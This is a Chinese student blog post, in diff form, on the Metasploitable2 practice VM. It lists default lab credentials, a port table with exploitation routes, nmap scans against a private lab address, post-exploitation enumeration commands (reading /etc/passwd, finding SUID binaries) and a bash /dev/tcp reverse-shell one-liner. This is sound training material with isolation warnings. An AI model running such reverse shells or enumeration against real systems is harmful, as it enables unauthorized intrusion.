@@ -1,0 +1,380 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <meta charset="utf-8">
+  
+  
+  <title>靶机Metasploitable2：一台“故意千疮百孔”的Linux | mjuasw</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no">
+  <meta name="description" content="ch2第14页把Metasploitable2和WinXP、Win7放在一起，称为“安装其他操作系统”——本质是靶机：一台被故意留下大量漏洞的虚拟机，专门用来练习。">
+<meta property="og:type" content="article">
+<meta property="og:title" content="靶机Metasploitable2：一台“故意千疮百孔”的Linux">
+<meta property="og:url" content="https://mjuasw.github.io/2026/10/03/metasploitable2/index.html">
+<meta property="og:site_name" content="mjuasw">
+<meta property="og:description" content="ch2第14页把Metasploitable2和WinXP、Win7放在一起，称为“安装其他操作系统”——本质是靶机：一台被故意留下大量漏洞的虚拟机，专门用来练习。">
+<meta property="og:locale" content="zh_CN">
+<meta property="article:published_time" content="2026-10-03T12:45:00.000Z">
+<meta property="article:modified_time" content="2026-12-06T02:58:32.829Z">
+<meta property="article:author" content="mjuasw">
+<meta property="article:tag" content="ch2">
+<meta property="article:tag" content="靶机">
+<meta property="article:tag" content="实践">
+<meta name="twitter:card" content="summary">
+  
+    <link rel="alternate" href="/atom.xml" title="mjuasw" type="application/atom+xml">
+  
+  
+    <link rel="shortcut icon" href="/favicon.png">
+  
+  
+    
+<link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/typeface-source-code-pro@0.0.71/index.min.css">
+
+  
+  
+<link rel="stylesheet" href="/css/style.css">
+
+  
+    
+<link rel="stylesheet" href="/fancybox/jquery.fancybox.min.css">
+
+  
+  
+<link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/fork-awesome@1.2.0/css/fork-awesome.min.css">
+
+<meta name="generator" content="Hexo 7.3.0"></head>
+
+<body>
+  <div id="container">
+    <div id="wrap">
+      <header id="header">
+  <div id="banner"></div>
+  <div id="header-outer" class="outer">
+    <div id="header-title" class="inner">
+      <h1 id="logo-wrap">
+        <a href="/" id="logo">mjuasw</a>
+      </h1>
+      
+        <h2 id="subtitle-wrap">
+          <a href="/" id="subtitle">渗透测试 · 学习笔记</a>
+        </h2>
+      
+    </div>
+    <div id="header-inner" class="inner">
+      <nav id="main-nav">
+        <a id="main-nav-toggle" class="nav-icon"><span class="fa fa-bars"></span></a>
+        
+          <a class="main-nav-link" href="/">Home</a>
+        
+          <a class="main-nav-link" href="/archives">Archives</a>
+        
+          <a class="main-nav-link" href="/reports/">实验报告</a>
+        
+      </nav>
+      <nav id="sub-nav">
+        
+        
+          <a class="nav-icon" href="/atom.xml" title="RSS 订阅"><span class="fa fa-rss"></span></a>
+        
+        <a class="nav-icon nav-search-btn" title="搜索"><span class="fa fa-search"></span></a>
+      </nav>
+      <div id="search-form-wrap">
+        <form action="//google.com/search" method="get" accept-charset="UTF-8" class="search-form"><input type="search" name="q" class="search-form-input" placeholder="搜索"><button type="submit" class="search-form-submit">&#xF002;</button><input type="hidden" name="sitesearch" value="https://mjuasw.github.io"></form>
+      </div>
+    </div>
+  </div>
+</header>
+
+      <div class="outer">
+        <section id="main"><article id="post-metasploitable2" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
+  <div class="article-meta">
+    <a href="/2026/10/03/metasploitable2/" class="article-date">
+  <time class="dt-published" datetime="2026-10-03T12:45:00.000Z" itemprop="datePublished">2026-10-03</time>
+</a>
+    
+  <div class="article-category">
+    <a class="article-category-link" href="/categories/%E9%9D%B6%E5%9C%BA/">-靶场</a>
+  </div>
+
+  </div>
+  <div class="article-inner">
+    
+    
+      <header class="article-header">
+        
+  
+    <h1 class="p-name article-title" itemprop="headline name">
+      靶机Metasploitable2：一台“故意千疮百孔”的Linux
+    </h1>
+  
+
+      </header>
+    
+    <div class="e-content article-entry" itemprop="articleBody">
+      
+        <p>ch2第14页把Metasploitable2和WinXP、Win7放在一起，称为“安装其他操作系统”——本质是<strong>靶机</strong>：一台被故意留下大量漏洞的虚拟机，专门用来练习。</p>
+<span id="more"></span>
+
+<p>##它是什么</p>
+<p>-基于Ubuntu 8.04（32位），由Rapid7维护，配合Metasploit教学使用<br>-预装了DVWA、Mutillidae、phpMyAdmin、TikiWiki、Tomcat等一堆“带洞”的Web应用<br>-默认账号：<code>msfadmin / msfadmin</code>（还有user&#x2F;user、service等）<br>-默认通过DHCP获取IP，在VMware NAT模式下通常落在VMnet8网段</p>
+<blockquote>
+<p><strong>警告</strong>：**Metasploitable2绝不能桥接到校园网或公网。**它开着telnet、rsh、vsftpd后门、distcc等历史漏洞，任何同网段的人都能直接拿下。实验一律使用NAT或仅主机模式。</p>
+</blockquote>
+<p>##它开着哪些端口</p>
+<table>
+<thead>
+<tr>
+<th>端口</th>
+<th>服务</th>
+<th>利用方向</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>21</td>
+<td>vsftpd 2.3.4</td>
+<td>笑脸后门（CVE-2011-2523）</td>
+</tr>
+<tr>
+<td>22</td>
+<td>OpenSSH</td>
+<td>弱口令爆破</td>
+</tr>
+<tr>
+<td>23</td>
+<td>telnet</td>
+<td>明文凭据</td>
+</tr>
+<tr>
+<td>25</td>
+<td>Postfix SMTP</td>
+<td>用户枚举</td>
+</tr>
+<tr>
+<td>80</td>
+<td>Apache + DVWA &#x2F; Mutillidae</td>
+<td>SQL注入、XSS、文件上传</td>
+</tr>
+<tr>
+<td>139 &#x2F; 445</td>
+<td>Samba</td>
+<td>共享枚举、远程代码执行</td>
+</tr>
+<tr>
+<td>512—514</td>
+<td>rsh &#x2F; rlogin</td>
+<td>无认证远程登录</td>
+</tr>
+<tr>
+<td>1099</td>
+<td>Java RMI</td>
+<td>反序列化</td>
+</tr>
+<tr>
+<td>1524</td>
+<td>ingreslock后门</td>
+<td>直接root shell</td>
+</tr>
+<tr>
+<td>2049</td>
+<td>NFS</td>
+<td>共享目录挂载</td>
+</tr>
+<tr>
+<td>3306</td>
+<td>MySQL</td>
+<td>空口令&#x2F;弱口令</td>
+</tr>
+<tr>
+<td>3632</td>
+<td>distcc</td>
+<td>命令执行</td>
+</tr>
+<tr>
+<td>5432</td>
+<td>PostgreSQL</td>
+<td>弱口令</td>
+</tr>
+<tr>
+<td>5900</td>
+<td>VNC</td>
+<td>弱口令</td>
+</tr>
+<tr>
+<td>6667</td>
+<td>UnrealIRCd</td>
+<td>后门</td>
+</tr>
+<tr>
+<td>8180</td>
+<td>Tomcat</td>
+<td>默认管理页&#x2F;部署WAR</td>
+</tr>
+</tbody></table>
+<p>##启动后的第一件事：扫描</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 1. 找靶机 IP（NAT 网段）</span></span><br><span class="line"><span class="built_in">sudo</span> nmap -sn 192.168.197.0/24</span><br><span class="line"></span><br><span class="line"><span class="comment"># 2. 全端口 + 版本识别（耗时几分钟，建议加 -T4）</span></span><br><span class="line"><span class="built_in">sudo</span> nmap -sS -sV -p- -T4 192.168.197.130</span><br><span class="line"></span><br><span class="line"><span class="comment"># 3. 默认脚本扫描，会直接把漏洞摆在你面前</span></span><br><span class="line"><span class="built_in">sudo</span> nmap -sC -sV 192.168.197.130</span><br><span class="line"></span><br><span class="line"><span class="comment"># 4. 用 Metasploit 的扫描模块做服务识别</span></span><br><span class="line">msfconsole -q -x <span class="string">&quot;db_nmap -sV 192.168.197.130; exit&quot;</span></span><br></pre></td></tr></table></figure>
+
+<h2 id="Web入口"><a href="#Web入口" class="headerlink" title="Web入口"></a>Web入口</h2><figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">http://192.168.197.130/dvwa/          DVWA（admin / password）</span><br><span class="line">http://192.168.197.130/mutillidae/    OWASP Mutillidae II</span><br><span class="line">http://192.168.197.130/phpMyAdmin/    phpMyAdmin（root / 空口令）</span><br><span class="line">http://192.168.197.130/tikiwiki/      TikiWiki</span><br><span class="line">http://192.168.197.130:8180/          Tomcat</span><br></pre></td></tr></table></figure>
+
+<p>##拿到shell之后</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">id</span>                    <span class="comment"># 当前权限</span></span><br><span class="line"><span class="built_in">uname</span> -a              <span class="comment"># 内核版本，决定提权方向</span></span><br><span class="line"><span class="built_in">cat</span> /etc/passwd       <span class="comment"># 有哪些用户</span></span><br><span class="line"><span class="built_in">sudo</span> -l               <span class="comment"># 能用 sudo 跑什么</span></span><br><span class="line">find / -perm -4000 -<span class="built_in">type</span> f 2&gt;/dev/null   <span class="comment"># SUID 提权排查</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 反弹 shell 的常见写法（攻击机监听 4444）</span></span><br><span class="line">nc -lvnp 4444</span><br><span class="line">bash -i &gt;&amp; /dev/tcp/192.168.197.129/4444 0&gt;&amp;1</span><br></pre></td></tr></table></figure>
+
+<p>##实验纪律</p>
+<p>靶机是用来“练手”的，不是用来“炫耀”的。三条自我约束：</p>
+<p>1.只在NAT &#x2F;仅主机网络里启动它，用完关机或挂起。<br>1.操作前打快照，玩坏了直接回滚，别在靶机里存任何真实数据。<br>1.把每一步命令和结果记进实验报告——过程比结果重要。</p>
+
+      
+    </div>
+    <footer class="article-footer">
+      <a data-url="https://mjuasw.github.io/2026/10/03/metasploitable2/" data-id="cmxb95i32000fz4abg6qp5al6" data-title="靶机Metasploitable2：一台“故意千疮百孔”的Linux" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      
+      
+      
+  <ul class="article-tag-list" itemprop="keywords"><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/ch2/" rel="tag">ch2</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/%E5%AE%9E%E8%B7%B5/" rel="tag">实践</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/%E9%9D%B6%E6%9C%BA/" rel="tag">靶机</a></li></ul>
+
+    </footer>
+  </div>
+  
+    
+<nav id="article-nav">
+  
+    <a href="/2026/10/13/ch4-curl-homework/" id="article-nav-newer" class="article-nav-link-wrap">
+      <strong class="article-nav-caption">前一篇</strong>
+      <div class="article-nav-title">
+        
+          主动扫描作业：curl的七种用法
+        
+      </div>
+    </a>
+  
+  
+    <a href="/2026/10/02/ch3-passive-scan-homework/" id="article-nav-older" class="article-nav-link-wrap">
+      <strong class="article-nav-caption">后一篇</strong>
+      <div class="article-nav-title">被动扫描作业：网络空间搜索引擎与子域名收集</div>
+    </a>
+  
+</nav>
+
+  
+</article>
+
+
+</section>
+        
+          <aside id="sidebar">
+  
+    
+  <div class="widget-wrap">
+    <h3 class="widget-title">分类</h3>
+    <div class="widget">
+      <ul class="category-list"><li class="category-list-item"><a class="category-list-link" href="/categories/%E5%AE%89%E5%85%A8/">-安全</a></li><li class="category-list-item"><a class="category-list-link" href="/categories/%E5%AE%9E%E9%AA%8C/">-实验</a></li><li class="category-list-item"><a class="category-list-link" href="/categories/%E7%AC%94%E8%AE%B0/">-笔记</a></li><li class="category-list-item"><a class="category-list-link" href="/categories/%E9%9D%B6%E5%9C%BA/">-靶场</a></li><li class="category-list-item"><a class="category-list-link" href="/categories/%E4%BD%9C%E4%B8%9A/">作业</a></li></ul>
+    </div>
+  </div>
+
+
+  
+    
+  <div class="widget-wrap">
+    <h3 class="widget-title">标签</h3>
+    <div class="widget">
+      <ul class="tag-list" itemprop="keywords"><li class="tag-list-item"><a class="tag-list-link" href="/tags/CSRF/" rel="tag">CSRF</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/HTTP/" rel="tag">HTTP</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/Kali/" rel="tag">Kali</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/PTES/" rel="tag">PTES</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/Pikachu/" rel="tag">Pikachu</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/PoC/" rel="tag">PoC</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/SQL%E6%B3%A8%E5%85%A5/" rel="tag">SQL注入</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/VMware/" rel="tag">VMware</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/XSS/" rel="tag">XSS</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/ZoomEye/" rel="tag">ZoomEye</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/ch1/" rel="tag">ch1</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/ch2/" rel="tag">ch2</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/curl/" rel="tag">curl</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/vsftpd/" rel="tag">vsftpd</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E4%B8%BB%E5%8A%A8%E6%89%AB%E6%8F%8F/" rel="tag">主动扫描</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E4%BD%9C%E4%B8%9A/" rel="tag">作业</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E4%BF%A1%E6%81%AF%E6%94%B6%E9%9B%86/" rel="tag">信息收集</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E5%89%8D%E7%AB%AF%E5%AE%89%E5%85%A8/" rel="tag">前端安全</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E5%91%BD%E4%BB%A4/" rel="tag">命令</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E5%AD%90%E5%9F%9F%E5%90%8D/" rel="tag">子域名</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E5%AE%9E%E8%B7%B5/" rel="tag">实践</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E5%AE%9E%E9%AA%8C/" rel="tag">实验</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0/" rel="tag">文件上传</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E6%9A%B4%E5%8A%9B%E7%A0%B4%E8%A7%A3/" rel="tag">暴力破解</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E6%A6%82%E5%BF%B5/" rel="tag">概念</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E6%B3%95%E5%BE%8B/" rel="tag">法律</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E6%B5%81%E7%A8%8B/" rel="tag">流程</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E6%BC%8F%E6%B4%9E%E6%89%AB%E6%8F%8F/" rel="tag">漏洞扫描</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E7%8E%AF%E5%A2%83/" rel="tag">环境</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E7%AD%89%E4%BF%9D/" rel="tag">等保</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E8%A2%AB%E5%8A%A8%E6%89%AB%E6%8F%8F/" rel="tag">被动扫描</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E8%BA%AB%E4%BB%BD%E8%AE%A4%E8%AF%81/" rel="tag">身份认证</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E9%9D%B6%E5%9C%BA/" rel="tag">靶场</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E9%9D%B6%E6%9C%BA/" rel="tag">靶机</a></li></ul>
+    </div>
+  </div>
+
+
+  
+    
+  <div class="widget-wrap">
+    <h3 class="widget-title">标签云</h3>
+    <div class="widget tagcloud">
+      <a href="/tags/CSRF/" style="font-size: 10px;">CSRF</a> <a href="/tags/HTTP/" style="font-size: 13.33px;">HTTP</a> <a href="/tags/Kali/" style="font-size: 10px;">Kali</a> <a href="/tags/PTES/" style="font-size: 10px;">PTES</a> <a href="/tags/Pikachu/" style="font-size: 13.33px;">Pikachu</a> <a href="/tags/PoC/" style="font-size: 10px;">PoC</a> <a href="/tags/SQL%E6%B3%A8%E5%85%A5/" style="font-size: 13.33px;">SQL注入</a> <a href="/tags/VMware/" style="font-size: 13.33px;">VMware</a> <a href="/tags/XSS/" style="font-size: 13.33px;">XSS</a> <a href="/tags/ZoomEye/" style="font-size: 10px;">ZoomEye</a> <a href="/tags/ch1/" style="font-size: 16.67px;">ch1</a> <a href="/tags/ch2/" style="font-size: 20px;">ch2</a> <a href="/tags/curl/" style="font-size: 10px;">curl</a> <a href="/tags/vsftpd/" style="font-size: 10px;">vsftpd</a> <a href="/tags/%E4%B8%BB%E5%8A%A8%E6%89%AB%E6%8F%8F/" style="font-size: 10px;">主动扫描</a> <a href="/tags/%E4%BD%9C%E4%B8%9A/" style="font-size: 10px;">作业</a> <a href="/tags/%E4%BF%A1%E6%81%AF%E6%94%B6%E9%9B%86/" style="font-size: 10px;">信息收集</a> <a href="/tags/%E5%89%8D%E7%AB%AF%E5%AE%89%E5%85%A8/" style="font-size: 10px;">前端安全</a> <a href="/tags/%E5%91%BD%E4%BB%A4/" style="font-size: 10px;">命令</a> <a href="/tags/%E5%AD%90%E5%9F%9F%E5%90%8D/" style="font-size: 10px;">子域名</a> <a href="/tags/%E5%AE%9E%E8%B7%B5/" style="font-size: 10px;">实践</a> <a href="/tags/%E5%AE%9E%E9%AA%8C/" style="font-size: 10px;">实验</a> <a href="/tags/%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0/" style="font-size: 10px;">文件上传</a> <a href="/tags/%E6%9A%B4%E5%8A%9B%E7%A0%B4%E8%A7%A3/" style="font-size: 10px;">暴力破解</a> <a href="/tags/%E6%A6%82%E5%BF%B5/" style="font-size: 10px;">概念</a> <a href="/tags/%E6%B3%95%E5%BE%8B/" style="font-size: 10px;">法律</a> <a href="/tags/%E6%B5%81%E7%A8%8B/" style="font-size: 10px;">流程</a> <a href="/tags/%E6%BC%8F%E6%B4%9E%E6%89%AB%E6%8F%8F/" style="font-size: 10px;">漏洞扫描</a> <a href="/tags/%E7%8E%AF%E5%A2%83/" style="font-size: 10px;">环境</a> <a href="/tags/%E7%AD%89%E4%BF%9D/" style="font-size: 10px;">等保</a> <a href="/tags/%E8%A2%AB%E5%8A%A8%E6%89%AB%E6%8F%8F/" style="font-size: 10px;">被动扫描</a> <a href="/tags/%E8%BA%AB%E4%BB%BD%E8%AE%A4%E8%AF%81/" style="font-size: 10px;">身份认证</a> <a href="/tags/%E9%9D%B6%E5%9C%BA/" style="font-size: 10px;">靶场</a> <a href="/tags/%E9%9D%B6%E6%9C%BA/" style="font-size: 10px;">靶机</a>
+    </div>
+  </div>
+
+  
+    
+  <div class="widget-wrap">
+    <h3 class="widget-title">归档</h3>
+    <div class="widget">
+      <ul class="archive-list"><li class="archive-list-item"><a class="archive-list-link" href="/archives/2026/11/">十一月 2026</a></li><li class="archive-list-item"><a class="archive-list-link" href="/archives/2026/10/">十月 2026</a></li><li class="archive-list-item"><a class="archive-list-link" href="/archives/2026/09/">九月 2026</a></li></ul>
+    </div>
+  </div>
+
+
+  
+    
+  <div class="widget-wrap">
+    <h3 class="widget-title">最新文章</h3>
+    <div class="widget">
+      <ul>
+        
+          <li>
+            <a href="/2026/11/29/pikachu-walkthrough/">皮卡丘靶场通关记录（44关）</a>
+          </li>
+        
+          <li>
+            <a href="/2026/11/12/ch12-13-frontend-login-analysis/">ch12-13作业：网站登录前端代码安全性分析</a>
+          </li>
+        
+          <li>
+            <a href="/2026/10/15/ch5-vulnscan-homework/">漏洞扫描作业：笑脸后门PoC与皮卡丘靶场</a>
+          </li>
+        
+          <li>
+            <a href="/2026/10/13/ch4-curl-homework/">主动扫描作业：curl的七种用法</a>
+          </li>
+        
+          <li>
+            <a href="/2026/10/03/metasploitable2/">靶机Metasploitable2：一台“故意千疮百孔”的Linux</a>
+          </li>
+        
+      </ul>
+    </div>
+  </div>
+
+  
+</aside>
+        
+      </div>
+      <footer id="footer">
+  
+  <div class="outer">
+    <div id="footer-info" class="inner">
+      
+      &copy; 2026 mjuasw<br>
+      Powered by <a href="https://hexo.io/" target="_blank">Hexo</a>
+    </div>
+  </div>
+</footer>
+
+    </div>
+    <nav id="mobile-nav">
+  
+    <a href="/" class="mobile-nav-link">Home</a>
+  
+    <a href="/archives" class="mobile-nav-link">Archives</a>
+  
+    <a href="/reports/" class="mobile-nav-link">实验报告</a>
+  
+</nav>
+    
+
+
+<script src="/js/jquery-3.6.4.min.js"></script>
+
+
+
+  
+<script src="/fancybox/jquery.fancybox.min.js"></script>
+
+
+
+
+<script src="/js/script.js"></script>
+
+
+
+
+
+  </div>
+</body>
+</html>
